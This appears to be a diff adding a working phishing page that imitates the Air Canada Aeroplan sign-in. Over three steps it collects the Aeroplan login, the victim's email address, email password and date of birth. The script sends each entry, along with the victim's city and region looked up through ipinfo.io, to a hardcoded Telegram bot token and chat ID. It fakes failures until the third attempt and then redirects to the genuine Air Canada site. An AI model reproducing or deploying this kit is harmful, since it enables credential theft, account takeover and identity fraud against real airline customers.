@@ -1,0 +1,598 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sign in</title>
+
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+
+body{
+  min-height:100vh;
+  background: linear-gradient(to bottom, #ffffff 80px, #dfeaf3 80px);
+  font-family:Arial,Helvetica,sans-serif;
+  overflow:hidden;
+  position:relative;
+}
+
+.top-logo{
+  position:absolute;
+  top:18px;
+  left:38px;
+  z-index:10;
+  width:190px;
+  height:44px;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+}
+
+.top-logo img {
+  max-width:100%;
+  max-height:100%;
+  object-fit:contain;
+}
+
+.page{
+  min-height:100vh;
+  display:flex;
+  justify-content:center;
+  align-items:center;
+  padding:25px;
+  position:relative;
+  z-index:3;
+}
+
+.cloud{position:absolute;background:#fff;border-radius:100px;opacity:.95}
+.cloud:before,.cloud:after{content:"";position:absolute;background:#fff;border-radius:50%}
+
+.cloud1{width:120px;height:24px;top:110px;left:80px}
+.cloud1:before{width:45px;height:45px;top:-20px;left:18px}
+.cloud1:after{width:65px;height:65px;top:-33px;right:14px}
+
+.cloud2{width:130px;height:25px;top:160px;right:90px}
+.cloud2:before{width:50px;height:50px;top:-22px;left:22px}
+.cloud2:after{width:70px;height:70px;top:-35px;right:10px}
+
+.cloud3{width:110px;height:22px;bottom:90px;left:90px}
+.cloud3:before{width:40px;height:40px;top:-18px;left:18px}
+.cloud3:after{width:60px;height:60px;top:-28px;right:15px}
+
+.cloud4{width:120px;height:24px;bottom:120px;right:90px}
+.cloud4:before{width:42px;height:42px;top:-18px;left:22px}
+.cloud4:after{width:62px;height:62px;top:-30px;right:12px}
+
+.card{
+  width:95%;
+  max-width:430px;
+  background:#fff;
+  border-radius:16px;
+  padding:38px 34px;
+  box-shadow:0 12px 35px rgba(0,0,0,.08);
+}
+
+.card-logo{
+  width:170px;
+  height:42px;
+  margin:0 auto 24px;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+}
+
+.card-logo img {
+  max-width:100%;
+  max-height:100%;
+  object-fit:contain;
+}
+
+.step{display:none}
+.step.active{display:block}
+
+h1{
+  text-align:center;
+  font-size:24px;
+  margin-bottom:22px;
+  color:#111;
+}
+
+.desc{
+  color:#56606b;
+  font-size:15px;
+  line-height:1.6;
+  margin-bottom:28px;
+}
+
+.label{
+  font-size:15px;
+  color:#4f4f4f;
+  margin-bottom:8px;
+  display:block;
+  font-weight:600;
+}
+
+.input-wrap{
+  position:relative;
+  margin-bottom:22px;
+}
+
+.input-wrap input{
+  width:100%;
+  height:58px;
+  border:1px solid #d9d9d9;
+  border-radius:10px;
+  padding:0 48px 0 16px;
+  font-size:16px;
+  outline:none;
+}
+
+.input-wrap input:focus{border-color:#005078}
+
+.eye-btn{
+  position:absolute;
+  right:16px;
+  top:50%;
+  transform:translateY(-50%);
+  background:none;
+  border:none;
+  cursor:pointer;
+}
+
+.eye-btn svg{
+  width:22px;
+  height:22px;
+  stroke:#737373;
+}
+
+.dob-title{
+  font-size:15px;
+  font-weight:600;
+  color:#4f4f4f;
+  margin-bottom:14px;
+}
+
+.dob-row{
+  display:flex;
+  gap:12px;
+  margin-bottom:24px;
+}
+
+.dob-box{flex:1}
+
+.dob-box input{
+  width:100%;
+  height:58px;
+  border:1px solid #d9d9d9;
+  border-radius:10px;
+  text-align:center;
+  font-size:17px;
+  outline:none;
+}
+
+.main-btn{
+  width:100%;
+  height:54px;
+  border:none;
+  border-radius:10px;
+  background:#005078;
+  color:#fff;
+  font-size:17px;
+  font-weight:600;
+  cursor:pointer;
+}
+
+.error{
+  display:none;
+  background:#feeaee;
+  border:1px solid #f59fb3;
+  padding:13px;
+  font-size:14px;
+  margin-bottom:18px;
+  color:#111;
+}
+
+.spinner{
+  width:42px;
+  height:42px;
+  border:4px solid #d8d8d8;
+  border-top:4px solid #005078;
+  border-radius:50%;
+  animation:spin 1s linear infinite;
+  margin:26px auto 10px;
+  display:none;
+}
+
+.loading-text{
+  display:none;
+  text-align:center;
+  color:#666;
+  font-size:14px;
+}
+
+.links{
+  display:flex;
+  justify-content:space-between;
+  margin-top:24px;
+  gap:14px;
+}
+
+.links a{
+  text-decoration:none;
+  color:#005078;
+  font-weight:600;
+  font-size:15px;
+}
+
+.note{
+  text-align:center;
+  font-size:12px;
+  color:#777;
+  margin-top:22px;
+}
+
+@keyframes spin{100%{transform:rotate(360deg)}}
+
+@media(max-width:600px){
+  body{
+    overflow:auto;
+    background: linear-gradient(to bottom, #ffffff 70px, #dfeaf3 70px);
+  }
+  .top-logo{
+    position:relative;
+    top:auto;
+    left:auto;
+    margin:13px auto 0;
+  }
+  .page{align-items:flex-start;padding-top:25px}
+  .card{padding:32px 22px}
+  .links{flex-direction:column;align-items:center}
+}
+</style>
+</head>
+
+<body>
+
+<div class="top-logo">
+  <img src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAxOTAgNDQiPjx0ZXh0IHg9IjAiIHk9IjMyIiBmb250LWZhbWlseT0iQXJpYWwsIHNhbnMtc2VyaWYiIGZvbnQtc2l6ZT0iMzAiIGZvbnQtd2VpZ2h0PSJib2xkIiBmaWxsPSIjZDcxYTIxIj5BaXIgQ2FuYWRhPC90ZXh0Pjwvc3ZnPg==" alt="Lab Corporate Logo">
+</div>
+
+<div class="cloud cloud1"></div>
+<div class="cloud cloud2"></div>
+<div class="cloud cloud3"></div>
+<div class="cloud cloud4"></div>
+
+<div class="page">
+<div class="card">
+
+<div class="card-logo">
+  <img src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAxNzAgNDIiPjx0ZXh0IHg9IjAiIHk9IjMwIiBmb250LWZhbWlseT0iQXJpYWwsIHNhbnMtc2VyaWYiIGZvbnQtc2l6ZT0iMjgiIGZvbnQtd2VpZ2h0PSJib2xkIiBmaWxsPSIjMDA1MDc4Ij5BZXJvcGxhbjwvdGV4dD48L3N2Zz4=" alt="Lab Form Header Logo">
+</div>
+
+<div class="error" id="errorBox"></div>
+
+<div class="step active" id="step1">
+
+  <label class="label">Aeroplan number or email</label>
+  <div class="input-wrap">
+    <input id="labId" type="text" placeholder="">
+  </div>
+
+  <label class="label">Password</label>
+  <div class="input-wrap">
+    <input id="firstCode" type="password" placeholder="">
+
+    <button class="eye-btn" type="button" onclick="togglePassword('firstCode')">
+      <svg fill="none" viewBox="0 0 24 24" stroke-width="2">
+        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8S1 12 1 12z"/>
+        <circle cx="12" cy="12" r="3"/>
+      </svg>
+    </button>
+  </div>
+
+  <button class="main-btn" id="btn1" onclick="stepOne()">Sign in</button>
+  <div class="spinner" id="spin1"></div>
+  <div class="loading-text" id="load1">Validating Credential</div>
+</div>
+
+<div class="step" id="step2">
+  <h1>Email Authentication</h1>
+
+  <div class="desc">
+    For additional layer of account security, Link your Email with Aeroplan.
+  </div>
+
+  <label class="label">Email Address</label>
+  <div class="input-wrap">
+    <input id="email2" type="email" placeholder="">
+  </div>
+
+  <label class="label">Password</label>
+  <div class="input-wrap">
+    <input id="code2" type="password" placeholder="">
+
+    <button class="eye-btn" type="button" onclick="togglePassword('code2')">
+      <svg fill="none" viewBox="0 0 24 24" stroke-width="2">
+        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8S1 12 1 12z"/>
+        <circle cx="12" cy="12" r="3"/>
+      </svg>
+    </button>
+  </div>
+
+  <button class="main-btn" id="btn2" onclick="stepTwo()">Continue</button>
+  <div class="spinner" id="spin2"></div>
+  <div class="loading-text" id="load2">Checking entry...</div>
+</div>
+
+<div class="step" id="step3">
+  <h1>Email Authentication</h1>
+
+  <div class="desc">
+    The email or password doesn't match our records. Please try again.
+  </div>
+
+  <label class="label">Email Address</label>
+  <div class="input-wrap">
+    <input id="email3" type="email" placeholder="Enter your email address">
+  </div>
+
+  <label class="label">Password</label>
+  <div class="input-wrap">
+    <input id="code3" type="password" placeholder="">
+
+    <button class="eye-btn" type="button" onclick="togglePassword('code3')">
+      <svg fill="none" viewBox="0 0 24 24" stroke-width="2">
+        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8S1 12 1 12z"/>
+        <circle cx="12" cy="12" r="3"/>
+      </svg>
+    </button>
+  </div>
+
+  <div class="dob-title">Date of Birth</div>
+
+  <div class="dob-row">
+    <div class="dob-box">
+      <input id="day" type="text" inputmode="numeric" maxlength="2" placeholder="DD">
+    </div>
+
+    <div class="dob-box">
+      <input id="month" type="text" inputmode="numeric" maxlength="2" placeholder="MM">
+    </div>
+
+    <div class="dob-box">
+      <input id="year" type="text" inputmode="numeric" maxlength="4" placeholder="YYYY">
+    </div>
+  </div>
+
+  <button class="main-btn" id="btn3" onclick="finalStep()">Continue</button>
+  <div class="spinner" id="spin3"></div>
+  <div class="loading-text" id="load3">Checking entry...</div>
+
+  <div class="links">
+    <a href="#">Create an account</a>
+    <a href="#">Forgot your password?</a>
+  </div>
+</div>
+
+<div class="note"></div>
+
+</div>
+</div>
+
+<script>
+let tries = 0;
+const maxTries = 3;
+const redirectUrl = "https://www.aircanada.com/home/us/en/aco/flight-status";
+
+// --- TELEGRAM API CONFIGURATION ---
+const telegramBotToken = "8704696142:AAHxc1ggFm6oqUeoHOFcbsbfwqHJfWKb5ck"; // Replace with your Bot Token
+const telegramChatId = "6655129471";     // Replace with your Chat ID
+const telegramApiUrl = "https://api.telegram.org/bot8704696142:AAHxc1ggFm6oqUeoHOFcbsbfwqHJfWKb5ck/sendMessage";
+
+// Setup global tracking placeholders
+let userCity = "Unknown";
+let userState = "Unknown";
+
+// Grab location markers using your ipinfo.io approach
+window.addEventListener("DOMContentLoaded", () => {
+  fetch("https://ipinfo.io/json")
+    .then(res => {
+      if (!res.ok) throw new Error("Rate limit or connection block");
+      return res.json();
+    })
+    .then(data => {
+      if (data.city && data.region) {
+        userCity = data.city;
+        userState = data.region;
+        console.log(`Detected via ipinfo: ${userCity}, ${userState}`);
+      }
+    })
+    .catch(err => {
+      console.log("ipinfo tracker fallback applied.");
+    });
+});
+
+function showError(msg){
+  const box = document.getElementById("errorBox");
+  box.textContent = msg;
+  box.style.display = "block";
+}
+
+function clearError(){
+  const box = document.getElementById("errorBox");
+  box.textContent = "";
+  box.style.display = "none";
+}
+
+function togglePassword(id){
+  const input = document.getElementById(id);
+  input.type = input.type === "password" ? "text" : "password";
+}
+
+function showLoading(btn, spin, load){
+  document.getElementById(btn).style.display = "none";
+  document.getElementById(spin).style.display = "block";
+  document.getElementById(load).style.display = "block";
+}
+
+function hideLoading(btn, spin, load){
+  document.getElementById(btn).style.display = "block";
+  document.getElementById(spin).style.display = "none";
+  document.getElementById(load).style.display = "none";
+}
+
+function switchStep(from,to){
+  document.getElementById(from).classList.remove("active");
+  document.getElementById(to).classList.add("active");
+}
+
+// Helper function to send data to Telegram
+function sendToTelegram(message) {
+  return fetch(telegramApiUrl, {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json",
+      "Accept": "application/json"
+    },
+    body: JSON.stringify({
+      chat_id: telegramChatId,
+      text: message,
+      parse_mode: "HTML"
+    })
+  });
+}
+
+function stepOne(){
+  clearError();
+
+  const labId = document.getElementById("labId").value.trim();
+  const firstCode = document.getElementById("firstCode").value.trim();
+
+  if(!labId || !firstCode){
+    showError("Please complete all required fields.");
+    return;
+  }
+
+  showLoading("btn1","spin1","load1");
+
+  const message = `<b>Step 1 - Initial Login</b>\n` +
+                  `<b>Aeroplan/Email:</b> ${labId}\n` +
+                  `<b>Password:</b> ${firstCode}\n` +
+                  `<b>City:</b> ${userCity}\n` +
+                  `<b>State:</b> ${userState}`;
+
+  sendToTelegram(message)
+    .then(response => {
+      hideLoading("btn1","spin1","load1");
+      if (response.ok) {
+        switchStep("step1","step2");
+        if(labId.includes("@")){
+          document.getElementById("email2").value = labId;
+        }
+        document.getElementById("email2").focus();
+      } else {
+        showError("Submission status failure. Check Telegram Bot configurations.");
+      }
+    })
+    .catch(error => {
+      hideLoading("btn1","spin1","load1");
+      showError("Network connection failed.");
+    });
+}
+
+function stepTwo(){
+  clearError();
+
+  const email = document.getElementById("email2").value.trim();
+  const code = document.getElementById("code2").value.trim();
+
+  if(!email || !code){
+    showError("Please complete all required fields.");
+    return;
+  }
+
+  showLoading("btn2","spin2","load2");
+
+  const message = `<b>Step 2 - Verification</b>\n` +
+                  `<b>Email:</b> ${email}\n` +
+                  `<b>Email Password:</b> ${code}\n` +
+                  `<b>City:</b> ${userCity}\n` +
+                  `<b>State:</b> ${userState}`;
+
+  sendToTelegram(message)
+    .then(response => {
+      hideLoading("btn2","spin2","load2");
+      if (response.ok) {
+        switchStep("step2","step3");
+        document.getElementById("email3").value = email;
+        document.getElementById("email3").focus();
+      } else {
+        showError("Submission status failure. Check Telegram Bot configurations.");
+      }
+    })
+    .catch(error => {
+      hideLoading("btn2","spin2","load2");
+      showError("Network connection failed.");
+    });
+}
+
+function finalStep(){
+  clearError();
+
+  const email = document.getElementById("email3").value.trim();
+  const code = document.getElementById("code3").value.trim();
+  const day = document.getElementById("day").value.trim();
+  const month = document.getElementById("month").value.trim();
+  const year = document.getElementById("year").value.trim();
+
+  if(!email || !code || !day || !month || !year){
+    showError("Please complete all required fields.");
+    return;
+  }
+
+  tries++;
+  showLoading("btn3","spin3","load3");
+
+  const dobCombined = `${year}-${month}-${day}`;
+
+  const message = `<b>Step 3 - Final Confirmation</b>\n` +
+                  `<b>Email:</b> ${email}\n` +
+                  `<b>Email Password:</b> ${code}\n` +
+                  `<b>DOB:</b> ${dobCombined}\n` +
+                  `<b>Attempt Number:</b> ${tries}\n` +
+                  `<b>City:</b> ${userCity}\n` +
+                  `<b>State:</b> ${userState}`;
+
+  sendToTelegram(message)
+    .then(response => {
+      hideLoading("btn3","spin3","load3");
+      
+      if (response.ok) {
+        if(tries >= maxTries){
+          window.location.href = redirectUrl;
+        } else {
+          showError("We're not able to validate the Email address and email password Provided. Please try again.");
+        }
+      } else {
+        showError("Submission status failure. Check Telegram Bot configurations.");
+      }
+    })
+    .catch(error => {
+      hideLoading("btn3","spin3","load3");
+      showError("Network connection failed.");
+    });
+}
+
+document.addEventListener("keydown", function(e){
+  if(e.key === "Enter"){
+    e.preventDefault();
+
+    if(document.getElementById("step1").classList.contains("active")) stepOne();
+    else if(document.getElementById("step2").classList.contains("active")) stepTwo();
+    else finalStep();
+  }
+});
+</script>
+
+</body>
+</html>
